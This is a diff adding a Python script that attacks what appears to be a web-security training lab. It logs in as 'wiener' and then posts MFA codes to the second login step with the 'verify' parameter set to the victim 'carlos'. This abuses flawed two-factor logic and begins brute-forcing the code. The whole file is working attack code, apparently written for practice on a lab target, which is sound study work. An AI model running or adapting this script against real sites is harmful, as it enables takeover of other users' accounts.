@@ -1,1 +1,31 @@
+import re
+import requests
 
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+login_url = f"{base_url}/login"
+mfa_url = f"{base_url}/login2"
+
+def get_csrf(html):
+    match = re.search(r'name="csrf"[^>]*value="([^"]+)"', html) or \
+            re.search(r'value="([^"]+)"[^>]*name="csrf"', html)
+    return match.group(1) if match else None
+
+session = requests.Session()
+
+
+session.get(f"{mfa_url}?verify=carlos", timeout=30)
+page = session.get(login_url, timeout=30)
+data = {'username': 'wiener', 'password': 'peter'}
+token = get_csrf(page.text)
+if token:
+    data['csrf'] = token
+login = session.post(login_url, data=data, allow_redirects=False, timeout=30)
+print(f"[*] Login: {login.status_code} -> {login.headers.get('Location', '')}")
+
+
+for code in ["0000", "0001", "0002"]:
+    r = session.post(mfa_url, data={'mfa-code': code, 'verify': 'carlos'},
+                     allow_redirects=False, timeout=30)
+    print(f"[*] {code}: status {r.status_code}, Location: {r.headers.get('Location', '')}")
+    if r.status_code != 200:
+        print(r.text[:200])
